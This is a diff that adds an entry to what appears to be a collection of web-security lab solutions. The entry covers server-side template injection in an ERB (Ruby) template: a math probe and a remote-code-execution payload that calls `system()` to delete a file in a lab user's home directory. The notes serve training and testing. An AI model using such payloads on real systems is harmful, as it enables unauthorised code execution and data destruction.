@@ -1068,3 +1068,21 @@ wrtz{{#with "s" as |string|}}
 ```
 
 ---
+
+### Basic server-side template injection
+
+**Methodology:** The `message` parameter is rendered through an ERB (Ruby) template. Confirm with a math probe, then use `system()` for RCE.
+
+**Payload(s):**
+
+Probe (renders 49):
+```
+<%= 7*7 %>
+```
+
+RCE:
+```
+<%= system("rm /home/carlos/morale.txt") %>
+```
+
+---
